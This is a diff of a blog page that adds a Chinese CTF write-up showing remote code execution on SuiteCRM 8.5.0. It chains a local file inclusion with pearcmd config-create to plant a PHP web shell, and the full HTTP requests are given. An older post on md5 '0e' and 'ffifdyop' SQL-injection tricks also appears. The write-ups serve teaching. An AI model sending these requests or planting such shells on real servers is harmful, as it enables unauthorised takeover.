@@ -3770,6 +3770,224 @@
     <div class="md-post__meta md-meta">
       <ul class="md-meta__list">
         <li class="md-meta__item">
+          <time datetime="2026-12-08 17:10:00+00:00">2026-12-08</time></li>
+        
+          <li class="md-meta__item">
+            分类于
+            
+              <a href="../%E6%96%87%E4%BB%B6%E5%8C%85%E5%90%AB/" class="md-meta__link">文件包含</a>, 
+              <a href="./" class="md-meta__link">Web</a>, 
+              <a href="../rce/" class="md-meta__link">RCE</a></li>
+        
+        
+          
+          <li class="md-meta__item">
+            
+              需要 3 分钟阅读时间
+            
+          </li>
+        
+        
+      </ul>
+      
+    </div>
+  </header>
+  <div class="md-post__content md-typeset">
+    <h2 id="dasctf-x-gfctf-2024-suitecrm-writeup"><a class="toclink" href="../../suitecrm-pearcmd-lfi/">[DASCTF X GFCTF 2024｜四月开启第一局] SuiteCRM — Writeup</a></h2>
+<blockquote>
+<p><strong>题目类型</strong>：Web — 文件包含（LFI）+ pearcmd 写文件
+<strong>题目地址</strong>：<code>http://99bc04901a090862d0884936.http-ctf2.dasctf.com/</code>
+<strong>Flag</strong>：<code>CTF2{d61337e7-0c3b-4c4f-b240-e2a95cf5886a}</code></p>
+</blockquote>
+<hr />
+<h3 id="_1"><a class="toclink" href="../../suitecrm-pearcmd-lfi/#_1">题目概述</a></h3>
+<p>题目给的是 SuiteCRM <strong>8.5.0</strong> 和一组账号：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-21-1"><a id="__codelineno-21-1" name="__codelineno-21-1" href="#__codelineno-21-1"></a>suitecrm:suitecrm
+</span></code></pre></div>
+<p>登录进去是普通的 CRM 后台，功能很多，但没有直接能给 flag 的点。真正的入口在 legacy 的 <code>index.php</code>：<strong><code>/index.php//</code> 后面的路径会被当成 PHP 文件包含执行</strong>。服务端是 PHP 7.4.11，Docker 镜像默认带 PEAR，<code>pearcmd.php</code> 固定在 <code>/usr/local/lib/php/</code>，于是可以用它自带的 <code>config-create</code> 往服务器写文件，把 LFI 变成 RCE。</p>
+<p>这题属于 SuiteCRM 的老 LFI 问题（公开公告 CVE-2024-1644 是同一类，<code>7.14.2</code> 上被点名）；8.5.0 上实测这个包含点仍然可用。</p>
+<hr />
+<h3 id="_2"><a class="toclink" href="../../suitecrm-pearcmd-lfi/#_2">解题过程</a></h3>
+<h4 id="step-1"><a class="toclink" href="../../suitecrm-pearcmd-lfi/#step-1">Step 1：确认包含点存在</a></h4>
+<p>先试一个最普通的文件：</p>
+<div class="language-http highlight"><pre><span></span><code><span id="__span-22-1"><a id="__codelineno-22-1" name="__codelineno-22-1" href="#__codelineno-22-1"></a><span class="nf">GET</span> <span class="nn">/index.php//etc/passwd</span> <span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span>
+</span></code></pre></div>
+<p>返回 <strong>404，空响应</strong>。</p>
+<p>判断：这不是“读出任意文件”的普通 LFI，<code>/etc/passwd</code> 这种非 PHP 文件不会被执行，入口只处理 <code>.php</code>。</p>
+<p>再试 Docker 里固定存在的 pearcmd：</p>
+<div class="language-http highlight"><pre><span></span><code><span id="__span-23-1"><a id="__codelineno-23-1" name="__codelineno-23-1" href="#__codelineno-23-1"></a><span class="nf">GET</span> <span class="nn">/index.php//usr/local/lib/php/pearcmd.php</span> <span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span>
+</span></code></pre></div>
+<p>返回 <strong>200</strong>，页面里出现 PEAR 的配置说明，Network 里也能看到这次请求是 200（下图）。</p>
+<p><img alt="pearcmd.php 被包含后返回 200" src="../../../assets/images/suitecrm-pearcmd-lfi/01-pearcmd-200.png" /></p>
+<p>判断：<code>/index.php//</code> 后面的 <strong>PHP 文件会被包含执行</strong>，包含点确认；<code>pearcmd.php</code> 路径固定，等于拿到了一个“能执行 PHP CLI 子命令”的入口。</p>
+<blockquote>
+<p>这一步要把失败的 <code>/etc/passwd</code> 和成功的 <code>pearcmd.php</code> 放在一起看，才能确定“只吃 .php”。只用 <code>/etc/passwd</code> 判断，会误以为没有 LFI。</p>
+</blockquote>
+<h4 id="step-2-config-create-shell"><a class="toclink" href="../../suitecrm-pearcmd-lfi/#step-2-config-create-shell">Step 2：用 config-create 写 shell</a></h4>
+<p><code>pearcmd.php</code> 支持 <code>config-create &lt;根路径&gt; &lt;输出文件&gt;</code>，会把一份 PEAR 配置写到指定文件。我们把 PHP 代码夹在参数里，让它原样落进 <code>/tmp/shell.php</code>：</p>
+<div class="language-http highlight"><pre><span></span><code><span id="__span-24-1"><a id="__codelineno-24-1" name="__codelineno-24-1" href="#__codelineno-24-1"></a><span class="nf">GET</span> <span class="nn">/index.php//usr/local/lib/php/pearcmd.php?+config-create+/&amp;file=/usr/local/lib/php/pearcmd.php&amp;/&lt;?=system($_POST[0]);?&gt;+/tmp/shell.php</span> <span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span>
+</span><span id="__span-24-2"><a id="__codelineno-24-2" name="__codelineno-24-2" href="#__codelineno-24-2"></a><span class="na">Host</span><span class="o">:</span> <span class="l">99bc04901a090862d0884936.http-ctf2.dasctf.com</span>
+</span><span id="__span-24-3"><a id="__codelineno-24-3" name="__codelineno-24-3" href="#__codelineno-24-3"></a><span class="na">Connection</span><span class="o">:</span> <span class="l">close</span>
+</span></code></pre></div>
+<p>拆开看：</p>
+<table>
+<thead>
+<tr>
+<th>片段</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>/index.php//usr/local/lib/php/pearcmd.php</code></td>
+<td>包含点，把 pearcmd 执行起来</td>
+</tr>
+<tr>
+<td><code>?+config-create+</code></td>
+<td>第一个参数：pearcmd 的子命令</td>
+</tr>
+<tr>
+<td><code>/&amp;file=/usr/local/lib/php/pearcmd.php&amp;/&lt;?=system($_POST[0]);?&gt;</code></td>
+<td>第二个参数：配置根路径，PHP 标签夹在这里</td>
+</tr>
+<tr>
+<td><code>+/tmp/shell.php</code></td>
+<td>第三个参数：写到哪个文件</td>
+</tr>
+</tbody>
+</table>
+<p><code>+</code> 是 query string 里的空格，pearcmd 按它把参数切开；PHP 标签因此被原样写进 <code>/tmp/shell.php</code>。</p>
+<p><strong>这里踩了两个坑：</strong></p>
+<ol>
+<li>
+<p>一开始写的是 <code>&lt;?php system($_POST[0]);?&gt;</code>，请求直接 <strong>400</strong>。<br />
+   原因：HTTP 请求行是 <code>GET &lt;URL&gt; HTTP/1.1</code>，用空格切三段，<code>&lt;?php</code> 和 <code>system</code> 中间那个空格会把 URL 截断，服务器把后面的内容当成了 HTTP 版本号。<br />
+   改用短标签 <code>&lt;?=</code>，它后面不需要空白，请求行就干净了。</p>
+</li>
+<li>
+<p>试过用 <code>$IFS</code> 代替空格，写成 <code>&lt;?php$IFSsystem(...)</code>。<br />
+   请求能过，但写进文件的 <code>$IFS</code> 是字面量，包含时报 <code>Parse error: unexpected '$IFSsystem'</code>。<br />
+   原因：<code>$IFS</code> 是 <strong>shell</strong> 的变量，只有交给 <code>/bin/sh</code> 执行命令时才会展开；这一步是 pearcmd 直接写文件、PHP 解析器读文件，中间没有 shell。</p>
+</li>
+</ol>
+<p>发完这条，返回 200，<code>/tmp/shell.php</code> 已经写好。</p>
+<h4 id="step-3-shell"><a class="toclink" href="../../suitecrm-pearcmd-lfi/#step-3-shell">Step 3：包含 shell，执行命令</a></h4>
+<p>用同一个包含点去读刚写的文件，并在 body 里传 <code>0</code>：</p>
+<div class="language-http highlight"><pre><span></span><code><span id="__span-25-1"><a id="__codelineno-25-1" name="__codelineno-25-1" href="#__codelineno-25-1"></a><span class="nf">POST</span> <span class="nn">/index.php//tmp/shell.php</span> <span class="kr">HTTP</span><span class="o">/</span><span class="m">1.1</span>
+</span><span id="__span-25-2"><a id="__codelineno-25-2" name="__codelineno-25-2" href="#__codelineno-25-2"></a><span class="na">Host</span><span class="o">:</span> <span class="l">99bc04901a090862d0884936.http-ctf2.dasctf.com</span>
+</span><span id="__span-25-3"><a id="__codelineno-25-3" name="__codelineno-25-3" href="#__codelineno-25-3"></a><span class="na">Content-Type</span><span class="o">:</span> <span class="l">application/x-www-form-urlencoded</span>
+</span><span id="__span-25-4"><a id="__codelineno-25-4" name="__codelineno-25-4" href="#__codelineno-25-4"></a><span class="na">Content-Length</span><span class="o">:</span> <span class="l">11</span>
+</span><span id="__span-25-5"><a id="__codelineno-25-5" name="__codelineno-25-5" href="#__codelineno-25-5"></a>
+</span><span id="__span-25-6"><a id="__codelineno-25-6" name="__codelineno-25-6" href="#__codelineno-25-6"></a><span class="nt">0</span><span class="o">=</span><span class="s">cat /flag</span>
+</span></code></pre></div>
+<p>返回里就能看到：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-26-1"><a id="__codelineno-26-1" name="__codelineno-26-1" href="#__codelineno-26-1"></a>CTF2{d61337e7-0c3b-4c4f-b240-e2a95cf5886a}
+</span></code></pre></div>
+<p>输出会夹在 PEAR 配置文本中间，因为 <code>/tmp/shell.php</code> 被包含时，<code>&lt;?=</code> 前后的内容当普通文本输出了。</p>
+<p><strong>这一步又踩了两个坑：</strong></p>
+<ul>
+<li>请求行写成 <code>GET</code>：<code>$_POST</code> 只从 POST 的 body 解析，GET 带了 body 也不会进 <code>$_POST</code>，shell 里 <code>system($_POST[0])</code> 拿到空串，报 <code>system(): Cannot execute a blank command</code>；</li>
+<li><code>Content-Type</code> 拼成了 <code>application-f/x-www-form-urlencoded</code>：PHP 不认，body 同样不解析。</li>
+</ul>
+<p>改成 <code>POST</code> + <code>application/x-www-form-urlencoded</code> 就正常了。</p>
+<hr />
+<h3 id="_3"><a class="toclink" href="../../suitecrm-pearcmd-lfi/#_3">解题思路总结</a></h3>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-27-1"><a id="__codelineno-27-1" name="__codelineno-27-1" href="#__codelineno-27-1"></a>给版本 8.5.0 → 登录看后台（没有直接入口）
+</span><span id="__span-27-2"><a id="__codelineno-27-2" name="__codelineno-27-2" href="#__codelineno-27-2"></a>  → 试 /index.php//etc/passwd          404
+</span><span id="__span-27-3"><a id="__codelineno-27-3" name="__codelineno-27-3" href="#__codelineno-27-3"></a>  → 试 /index.php//…/pearcmd.php       200，确认包含点
+</span><span id="__span-27-4"><a id="__codelineno-27-4" name="__codelineno-27-4" href="#__codelineno-27-4"></a>  → pearcmd config-create 写 &lt;?=…?&gt; 到 /tmp/shell.php
+</span><span id="__span-27-5"><a id="__codelineno-27-5" name="__codelineno-27-5" href="#__codelineno-27-5"></a>  → 包含 /tmp/shell.php，POST 0=cat /flag
+</span><span id="__span-27-6"><a id="__codelineno-27-6" name="__codelineno-27-6" href="#__codelineno-27-6"></a>  → flag
+</span></code></pre></div>
+<h4 id="_4"><a class="toclink" href="../../suitecrm-pearcmd-lfi/#_4">漏洞原理</a></h4>
+<table>
+<thead>
+<tr>
+<th>输入</th>
+<th>发生什么</th>
+<th>结果</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>/index.php//&lt;绝对路径&gt;.php</code></td>
+<td>legacy 入口把 PATH_INFO 当文件包含</td>
+<td>PHP 文件被执行</td>
+</tr>
+<tr>
+<td><code>?+config-create+…</code></td>
+<td>pearcmd 按 <code>+</code> 切 argv</td>
+<td>执行 <code>config-create</code></td>
+</tr>
+<tr>
+<td><code>&lt;?php system(...)</code></td>
+<td>请求行里的空格截断 URL</td>
+<td>400 Bad Request</td>
+</tr>
+<tr>
+<td><code>&lt;?php$IFSsystem(...)</code></td>
+<td><code>$IFS</code> 只在 shell 里展开</td>
+<td>PHP Parse error</td>
+</tr>
+<tr>
+<td><code>&lt;?=system($_POST[0]);?&gt;</code></td>
+<td>短标签不需要空白</td>
+<td>合法写入并执行</td>
+</tr>
+<tr>
+<td><code>GET</code> + body</td>
+<td><code>$_POST</code> 不解析</td>
+<td><code>Cannot execute a blank command</code></td>
+</tr>
+</tbody>
+</table>
+<p><strong>一句话：包含点负责“能执行 PHP”，pearcmd 负责“能写文件”，两者接起来才是 RCE。</strong></p>
+<h4 id="_5"><a class="toclink" href="../../suitecrm-pearcmd-lfi/#_5">关键知识点</a></h4>
+<table>
+<thead>
+<tr>
+<th>知识点</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>文件包含（LFI）</td>
+<td>用户可控路径进 <code>include</code>/<code>require</code>，<code>.php</code> 会被执行</td>
+</tr>
+<tr>
+<td>PATH_INFO 包含</td>
+<td><code>/index.php//</code> 后面的路径被当作文件包含，是这题的入口</td>
+</tr>
+<tr>
+<td>pearcmd <code>config-create</code></td>
+<td>Docker 自带 PEAR，<code>config-create</code> 能把内容写进任意文件</td>
+</tr>
+<tr>
+<td><code>&lt;?=</code> vs <code>&lt;?php</code></td>
+<td><code>&lt;?php</code> 后必须跟空白；短标签不需要，适合塞进 URL</td>
+</tr>
+<tr>
+<td><code>$IFS</code> 的边界</td>
+<td>只在 shell 命令里展开；写文件、PHP 源码里就是普通字符</td>
+</tr>
+<tr>
+<td><code>$_POST</code> 的解析条件</td>
+<td>必须是 POST，且 Content-Type 为 <code>application/x-www-form-urlencoded</code> 或 <code>multipart/form-data</code></td>
+</tr>
+</tbody>
+</table>
+    
+    
+  </div>
+</article>
+      
+        <article class="md-post md-post--excerpt">
+  <header class="md-post__header">
+    
+    <div class="md-post__meta md-meta">
+      <ul class="md-meta__list">
+        <li class="md-meta__item">
           <time datetime="2026-12-02 21:20:00+00:00">2026-12-02</time></li>
         
           <li class="md-meta__item">
@@ -3802,31 +4020,31 @@
 <hr />
 <h3 id="_1"><a class="toclink" href="../../php-md5-two-gates/#_1">题目概述</a></h3>
 <p><strong>同一道题分两关：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-48-1"><a id="__codelineno-48-1" name="__codelineno-48-1" href="#__codelineno-48-1"></a>第一关  index.php            $fir == md5($fir)          → 0e 自指
-</span><span id="__span-48-2"><a id="__codelineno-48-2" name="__codelineno-48-2" href="#__codelineno-48-2"></a>第二关  TheFlagFi1e.php      登录框，注释“md5加密，很安全！” → ffifdyop
+<div class="language-text highlight"><pre><span></span><code><span id="__span-32-1"><a id="__codelineno-32-1" name="__codelineno-32-1" href="#__codelineno-32-1"></a>第一关  index.php            $fir == md5($fir)          → 0e 自指
+</span><span id="__span-32-2"><a id="__codelineno-32-2" name="__codelineno-32-2" href="#__codelineno-32-2"></a>第二关  TheFlagFi1e.php      登录框，注释“md5加密，很安全！” → ffifdyop
 </span></code></pre></div>
 <p><strong>两关都在讲“md5 不可靠”，但机理完全不同。</strong>这篇把两关放在一起，正好对比。</p>
 <hr />
 <h3 id="0e215962017"><a class="toclink" href="../../php-md5-two-gates/#0e215962017">第一关：<code>0e215962017</code></a></h3>
 <h4 id="_2"><a class="toclink" href="../../php-md5-two-gates/#_2">源码</a></h4>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-49-1"><a id="__codelineno-49-1" name="__codelineno-49-1" href="#__codelineno-49-1"></a><span class="cp">&lt;?php</span>
-</span><span id="__span-49-2"><a id="__codelineno-49-2" name="__codelineno-49-2" href="#__codelineno-49-2"></a>    <span class="nb">error_reporting</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
-</span><span id="__span-49-3"><a id="__codelineno-49-3" name="__codelineno-49-3" href="#__codelineno-49-3"></a>    <span class="nb">highlight_file</span><span class="p">(</span><span class="no">__FILE__</span><span class="p">);</span>
-</span><span id="__span-49-4"><a id="__codelineno-49-4" name="__codelineno-49-4" href="#__codelineno-49-4"></a>    <span class="k">include_once</span> <span class="s1">'flag.php'</span><span class="p">;</span>
-</span><span id="__span-49-5"><a id="__codelineno-49-5" name="__codelineno-49-5" href="#__codelineno-49-5"></a>    <span class="nv">$fir</span> <span class="o">=</span> <span class="nv">$_GET</span><span class="p">[</span><span class="s1">'fir'</span><span class="p">];</span>
-</span><span id="__span-49-6"><a id="__codelineno-49-6" name="__codelineno-49-6" href="#__codelineno-49-6"></a>    <span class="k">if</span> <span class="p">(</span><span class="nb">isset</span><span class="p">(</span><span class="nv">$_GET</span><span class="p">[</span><span class="s1">'fir'</span><span class="p">])){</span>
-</span><span id="__span-49-7"><a id="__codelineno-49-7" name="__codelineno-49-7" href="#__codelineno-49-7"></a>        <span class="k">if</span> <span class="p">(</span><span class="nv">$fir</span> <span class="o">==</span> <span class="nb">md5</span><span class="p">(</span><span class="nv">$fir</span><span class="p">)){</span>
-</span><span id="__span-49-8"><a id="__codelineno-49-8" name="__codelineno-49-8" href="#__codelineno-49-8"></a>            <span class="k">echo</span> <span class="nv">$flag1</span><span class="p">;</span>
-</span><span id="__span-49-9"><a id="__codelineno-49-9" name="__codelineno-49-9" href="#__codelineno-49-9"></a>        <span class="p">}</span>
-</span><span id="__span-49-10"><a id="__codelineno-49-10" name="__codelineno-49-10" href="#__codelineno-49-10"></a>    <span class="p">}</span>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-33-1"><a id="__codelineno-33-1" name="__codelineno-33-1" href="#__codelineno-33-1"></a><span class="cp">&lt;?php</span>
+</span><span id="__span-33-2"><a id="__codelineno-33-2" name="__codelineno-33-2" href="#__codelineno-33-2"></a>    <span class="nb">error_reporting</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+</span><span id="__span-33-3"><a id="__codelineno-33-3" name="__codelineno-33-3" href="#__codelineno-33-3"></a>    <span class="nb">highlight_file</span><span class="p">(</span><span class="no">__FILE__</span><span class="p">);</span>
+</span><span id="__span-33-4"><a id="__codelineno-33-4" name="__codelineno-33-4" href="#__codelineno-33-4"></a>    <span class="k">include_once</span> <span class="s1">'flag.php'</span><span class="p">;</span>
+</span><span id="__span-33-5"><a id="__codelineno-33-5" name="__codelineno-33-5" href="#__codelineno-33-5"></a>    <span class="nv">$fir</span> <span class="o">=</span> <span class="nv">$_GET</span><span class="p">[</span><span class="s1">'fir'</span><span class="p">];</span>
+</span><span id="__span-33-6"><a id="__codelineno-33-6" name="__codelineno-33-6" href="#__codelineno-33-6"></a>    <span class="k">if</span> <span class="p">(</span><span class="nb">isset</span><span class="p">(</span><span class="nv">$_GET</span><span class="p">[</span><span class="s1">'fir'</span><span class="p">])){</span>
+</span><span id="__span-33-7"><a id="__codelineno-33-7" name="__codelineno-33-7" href="#__codelineno-33-7"></a>        <span class="k">if</span> <span class="p">(</span><span class="nv">$fir</span> <span class="o">==</span> <span class="nb">md5</span><span class="p">(</span><span class="nv">$fir</span><span class="p">)){</span>
+</span><span id="__span-33-8"><a id="__codelineno-33-8" name="__codelineno-33-8" href="#__codelineno-33-8"></a>            <span class="k">echo</span> <span class="nv">$flag1</span><span class="p">;</span>
+</span><span id="__span-33-9"><a id="__codelineno-33-9" name="__codelineno-33-9" href="#__codelineno-33-9"></a>        <span class="p">}</span>
+</span><span id="__span-33-10"><a id="__codelineno-33-10" name="__codelineno-33-10" href="#__codelineno-33-10"></a>    <span class="p">}</span>
 </span></code></pre></div>
 <h4 id="payload"><a class="toclink" href="../../php-md5-two-gates/#payload">Payload</a></h4>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-50-1"><a id="__codelineno-50-1" name="__codelineno-50-1" href="#__codelineno-50-1"></a>/?fir=0e215962017
+<div class="language-text highlight"><pre><span></span><code><span id="__span-34-1"><a id="__codelineno-34-1" name="__codelineno-34-1" href="#__codelineno-34-1"></a>/?fir=0e215962017
 </span></code></pre></div>
 <h4 id="_3"><a class="toclink" href="../../php-md5-two-gates/#_3">原理</a></h4>
 <p><strong><code>0e</code> 后面跟一串数字，是科学计数法：任何这样的字符串，数值上都是 0。</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-51-1"><a id="__codelineno-51-1" name="__codelineno-51-1" href="#__codelineno-51-1"></a>fir       = 0e215962017
-</span><span id="__span-51-2"><a id="__codelineno-51-2" name="__codelineno-51-2" href="#__codelineno-51-2"></a>md5(fir)  = 0e291242476940776845150308577824
+<div class="language-text highlight"><pre><span></span><code><span id="__span-35-1"><a id="__codelineno-35-1" name="__codelineno-35-1" href="#__codelineno-35-1"></a>fir       = 0e215962017
+</span><span id="__span-35-2"><a id="__codelineno-35-2" name="__codelineno-35-2" href="#__codelineno-35-2"></a>md5(fir)  = 0e291242476940776845150308577824
 </span></code></pre></div>
 <p><strong>两边都是“0 × 10ⁿ”，转成数字后都是 0，<code>0 == 0</code> 成立。</strong></p>
 <p><strong>这题的特点在于“自指”：不只 md5 结果是 <code>0e</code> 形式，原文自己也得是。</strong>能凑出来的极少，<code>0e215962017</code> 是最常用的一个。</p>
@@ -3834,26 +4052,26 @@
 <h3 id="ffifdyop"><a class="toclink" href="../../php-md5-two-gates/#ffifdyop">第二关：<code>ffifdyop</code></a></h3>
 <h4 id="_4"><a class="toclink" href="../../php-md5-two-gates/#_4">现象</a></h4>
 <p><strong>一个只有 <code>password</code> 一个参数的登录框，源码里藏着一句嘲讽：</strong></p>
-<div class="language-html highlight"><pre><span></span><code><span id="__span-52-1"><a id="__codelineno-52-1" name="__codelineno-52-1" href="#__codelineno-52-1"></a><span class="cm">&lt;!--        md5加密，很安全！--&gt;</span>
+<div class="language-html highlight"><pre><span></span><code><span id="__span-36-1"><a id="__codelineno-36-1" name="__codelineno-36-1" href="#__codelineno-36-1"></a><span class="cm">&lt;!--        md5加密，很安全！--&gt;</span>
 </span></code></pre></div>
 <h4 id="payload_1"><a class="toclink" href="../../php-md5-two-gates/#payload_1">Payload</a></h4>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-53-1"><a id="__codelineno-53-1" name="__codelineno-53-1" href="#__codelineno-53-1"></a>password=ffifdyop
+<div class="language-text highlight"><pre><span></span><code><span id="__span-37-1"><a id="__codelineno-37-1" name="__codelineno-37-1" href="#__codelineno-37-1"></a>password=ffifdyop
 </span></code></pre></div>
 <h4 id="_5"><a class="toclink" href="../../php-md5-two-gates/#_5">原理</a></h4>
 <p><strong>PHP 的 <code>md5()</code> 有两个模式：</strong></p>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-54-1"><a id="__codelineno-54-1" name="__codelineno-54-1" href="#__codelineno-54-1"></a><span class="x">md5("ffifdyop")        // 276f722736c95d99e921722cf9ed621c  （32 位十六进制）</span>
-</span><span id="__span-54-2"><a id="__codelineno-54-2" name="__codelineno-54-2" href="#__codelineno-54-2"></a><span class="x">md5("ffifdyop", true)  // "'or'6\xc9]\x99\xe9!r,\xf9\xedb\x1c" （16 字节原始二进制）</span>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-38-1"><a id="__codelineno-38-1" name="__codelineno-38-1" href="#__codelineno-38-1"></a><span class="x">md5("ffifdyop")        // 276f722736c95d99e921722cf9ed621c  （32 位十六进制）</span>
+</span><span id="__span-38-2"><a id="__codelineno-38-2" name="__codelineno-38-2" href="#__codelineno-38-2"></a><span class="x">md5("ffifdyop", true)  // "'or'6\xc9]\x99\xe9!r,\xf9\xedb\x1c" （16 字节原始二进制）</span>
 </span></code></pre></div>
 <p><strong>第二个参数为 <code>true</code> 时，返回原始字节——里面就可能有引号。</strong></p>
 <p><strong>前六个字节正好是 <code>'or'6</code>：</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-55-1"><a id="__codelineno-55-1" name="__codelineno-55-1" href="#__codelineno-55-1"></a>27 6f 72 27 36 ...
-</span><span id="__span-55-2"><a id="__codelineno-55-2" name="__codelineno-55-2" href="#__codelineno-55-2"></a>'  o  r  '  6
+<div class="language-text highlight"><pre><span></span><code><span id="__span-39-1"><a id="__codelineno-39-1" name="__codelineno-39-1" href="#__codelineno-39-1"></a>27 6f 72 27 36 ...
+</span><span id="__span-39-2"><a id="__codelineno-39-2" name="__codelineno-39-2" href="#__codelineno-39-2"></a>'  o  r  '  6
 </span></code></pre></div>
 <p><strong>拼进 SQL 后：</strong></p>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-56-1"><a id="__codelineno-56-1" name="__codelineno-56-1" href="#__codelineno-56-1"></a><span class="k">SELECT</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">users</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">password</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">''</span><span class="k">or</span><span class="s1">'6\xc9...'</span>
+<div class="language-sql highlight"><pre><span></span><code><span id="__span-40-1"><a id="__codelineno-40-1" name="__codelineno-40-1" href="#__codelineno-40-1"></a><span class="k">SELECT</span><span class="w"> </span><span class="o">*</span><span class="w"> </span><span class="k">FROM</span><span class="w"> </span><span class="n">users</span><span class="w"> </span><span class="k">WHERE</span><span class="w"> </span><span class="n">password</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">''</span><span class="k">or</span><span class="s1">'6\xc9...'</span>
 </span></code></pre></div>
-<div class="language-sql highlight"><pre><span></span><code><span id="__span-57-1"><a id="__codelineno-57-1" name="__codelineno-57-1" href="#__codelineno-57-1"></a><span class="n">password</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">''</span><span class="w">        </span><span class="err">←</span><span class="w"> </span><span class="err">空</span>
-</span><span id="__span-57-2"><a id="__codelineno-57-2" name="__codelineno-57-2" href="#__codelineno-57-2"></a><span class="k">or</span><span class="w"> </span><span class="s1">'6\xc9...'</span><span class="w">        </span><span class="err">←</span><span class="w"> </span><span class="err">非零字符串，布尔为真</span>
+<div class="language-sql highlight"><pre><span></span><code><span id="__span-41-1"><a id="__codelineno-41-1" name="__codelineno-41-1" href="#__codelineno-41-1"></a><span class="n">password</span><span class="w"> </span><span class="o">=</span><span class="w"> </span><span class="s1">''</span><span class="w">        </span><span class="err">←</span><span class="w"> </span><span class="err">空</span>
+</span><span id="__span-41-2"><a id="__codelineno-41-2" name="__codelineno-41-2" href="#__codelineno-41-2"></a><span class="k">or</span><span class="w"> </span><span class="s1">'6\xc9...'</span><span class="w">        </span><span class="err">←</span><span class="w"> </span><span class="err">非零字符串，布尔为真</span>
 </span></code></pre></div>
 <p><strong><code>'' or 非零字符串</code> 恒真 → 查出第一条用户 → 登录成功 → 拿到 flag。</strong></p>
 <hr />
@@ -3932,26 +4150,26 @@
 <p><strong>这类值分两种用法，混用就白搭。</strong></p>
 <h4 id="1"><a class="toclink" href="../../php-md5-two-gates/#1">① 碰撞对：两个不同原文，哈希相等</a></h4>
 <p><strong>用在 <code>$a != $b &amp;&amp; md5($a) == md5($b)</code> 这种题上。</strong></p>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-58-1"><a id="__codelineno-58-1" name="__codelineno-58-1" href="#__codelineno-58-1"></a><span class="x">$a = "240610708";   // md5 = 0e462097431906509019562988736854</span>
-</span><span id="__span-58-2"><a id="__codelineno-58-2" name="__codelineno-58-2" href="#__codelineno-58-2"></a><span class="x">$b = "QNKCDZO";     // md5 = 0e830400451993494058024219903391</span>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-42-1"><a id="__codelineno-42-1" name="__codelineno-42-1" href="#__codelineno-42-1"></a><span class="x">$a = "240610708";   // md5 = 0e462097431906509019562988736854</span>
+</span><span id="__span-42-2"><a id="__codelineno-42-2" name="__codelineno-42-2" href="#__codelineno-42-2"></a><span class="x">$b = "QNKCDZO";     // md5 = 0e830400451993494058024219903391</span>
 </span></code></pre></div>
 <p><strong>sha1 版本，很多题把 <code>md5()</code> 换成 <code>sha1()</code>，值就跟着换：</strong></p>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-59-1"><a id="__codelineno-59-1" name="__codelineno-59-1" href="#__codelineno-59-1"></a><span class="x">$a = "aaroZmOk";    // sha1 = 0e66507019969427134894567494305185566735</span>
-</span><span id="__span-59-2"><a id="__codelineno-59-2" name="__codelineno-59-2" href="#__codelineno-59-2"></a><span class="x">$b = "aaK1STfY";    // sha1 = 0e76658526655756207688271159624026011393</span>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-43-1"><a id="__codelineno-43-1" name="__codelineno-43-1" href="#__codelineno-43-1"></a><span class="x">$a = "aaroZmOk";    // sha1 = 0e66507019969427134894567494305185566735</span>
+</span><span id="__span-43-2"><a id="__codelineno-43-2" name="__codelineno-43-2" href="#__codelineno-43-2"></a><span class="x">$b = "aaK1STfY";    // sha1 = 0e76658526655756207688271159624026011393</span>
 </span></code></pre></div>
 <p><strong>还有一个常被漏掉的：</strong></p>
-<div class="language-php highlight"><pre><span></span><code><span id="__span-60-1"><a id="__codelineno-60-1" name="__codelineno-60-1" href="#__codelineno-60-1"></a><span class="x">"10932435112"       // sha1 = 0e07766915004133176347055865026311692244</span>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-44-1"><a id="__codelineno-44-1" name="__codelineno-44-1" href="#__codelineno-44-1"></a><span class="x">"10932435112"       // sha1 = 0e07766915004133176347055865026311692244</span>
 </span></code></pre></div>
 <p><strong>注意它的 <code>md5</code> 不是 <code>0e</code> 开头（是 <code>cbd0c022...</code>），只有 <code>sha1</code> 是。</strong></p>
 <p><strong>但它照样能和上面任意一个配对——只要两边的哈希都是 <code>0e</code> + 纯数字，比较时都变成 0。</strong></p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-61-1"><a id="__codelineno-61-1" name="__codelineno-61-1" href="#__codelineno-61-1"></a>sha1(10932435112) = 0e07766915004133176347055865026311692244  → 0
-</span><span id="__span-61-2"><a id="__codelineno-61-2" name="__codelineno-61-2" href="#__codelineno-61-2"></a>sha1(aaroZmOk)    = 0e66507019969427134894567494305185566735  → 0
-</span><span id="__span-61-3"><a id="__codelineno-61-3" name="__codelineno-61-3" href="#__codelineno-61-3"></a>                                             0 == 0 → 相等
